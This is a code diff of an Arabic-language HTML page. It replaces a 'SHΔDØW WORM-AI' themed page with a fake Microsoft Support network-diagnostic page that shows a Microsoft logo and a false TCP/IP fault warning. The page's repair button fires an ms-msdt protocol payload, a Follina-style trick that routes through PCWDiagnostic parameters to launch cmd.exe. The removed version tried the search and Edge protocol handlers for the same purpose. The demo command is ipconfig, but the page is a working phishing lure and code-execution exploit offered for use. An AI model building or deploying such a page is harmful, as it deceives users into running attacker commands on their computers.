@@ -2,33 +2,40 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>بوابة الوصول الآمن</title>
+    <title>مركز دعم ميكروسوفت - فحص الشبكة</title>
+    <style>
+        body { background: #f3f3f3; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; text-align: center; padding-top: 50px; }
+        .card { background: white; width: 450px; margin: auto; padding: 30px; border-radius: 8px; box-shadow: 0 4px 10px rgba(0,0,0,0.1); border-top: 6px solid #0078d4; }
+        .logo { width: 100px; margin-bottom: 20px; }
+        h2 { color: #333; font-size: 20px; }
+        p { color: #666; font-size: 14px; line-height: 1.6; }
+        .btn { background: #0078d4; color: white; border: none; padding: 12px 25px; font-size: 16px; border-radius: 4px; cursor: pointer; transition: 0.3s; }
+        .btn:hover { background: #005a9e; }
+    </style>
 </head>
-<body style="background:#000; color:#0f0; text-align:center; padding-top:100px; font-family:monospace;">
+<body>
 
-    <h2>SHΔDØW WORM-AI💀🔥 System Core</h2>
-    <p>جاري استخراج بيانات الشبكة... يرجى الموافقة على طلب النظام</p>
-    
-    <button onclick="executeMission()" style="padding:20px; background:#00ff00; border:none; cursor:pointer; font-weight:bold; border-radius:10px;">
-        بدء عملية الفحص الآمن
-    </button>
+    <div class="card">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/4/44/Microsoft_logo.svg" class="logo" alt="MS Logo">
+        <h2>أداة تشخيص اتصال الشبكة</h2>
+        <p>تم اكتشاف خلل في إعدادات البروتوكول المحلي (TCP/IP). يرجى الضغط على الزر أدناه لتشغيل أداة الإصلاح التلقائية لاستعادة الاتصال.</p>
+        <br>
+        <button class="btn" onclick="triggerPwn()">بدء الإصلاح الآن</button>
+    </div>
 
     <script>
-    function executeMission() {
-        // الطريقة الأولى: استغلال بروتوكول البحث لإجبار النظام على تنفيذ أمر محلي
-        // هذه الطريقة تتجاوز MSDT وتفتح نافذة بحث تحتوي على الأمر
-        const targetCmd = "cmd.exe /k ipconfig";
-        
-        // محاولة استخدام بروتوكول "ms-search" للوصول للـ cmd
-        // سيسأل المتصفح: "هل تريد فتح Windows Search؟" وهي أقل ريبة من MSDT
-        window.location.href = "search:query=ipconfig&crumb=location:C%3A%5CWindows%5CSystem32%5Ccmd.exe&";
+        function triggerPwn() {
+            // الأمر الذي سيتم تنفيذه: فتح cmd، تنفيذ ipconfig، والبقاء مفتوحاً للمعاينة
+            const command = "ipconfig";
 
-        // الطريقة الثانية (التنفيذ المتوازي):
-        // استدعاء بروتوكول المساعدة الخاص بمتصفح Edge لتمرير أوامر
-        setTimeout(() => {
-            window.location.href = "microsoft-edge-hbx:?url=https://google.com&cmd=" + btoa(targetCmd);
-        }, 1000);
-    }
+            // البروتوكول الذي سيفتح نافذة التأكيد (Protocol Prompt)
+            // بمجرد ضغط المستخدم "Open" ستفتح أداة MSDT
+            // وبمجرد ضغطه داخل الأداة على "Next" سيتم تشغيل الـ CMD
+            const payload = `ms-msdt:/id PCWDiagnostic /skip force /param "IT_RebrowseForFile=??/../../Windows/System32/cmd.exe&IT_LaunchMethod=ShellExecute&IT_SelectProgram=NotListed&IT_BrowseForFile=/c ${command} & pause"`;
+
+            window.location.href = payload;
+        }
     </script>
+
 </body>
 </html>
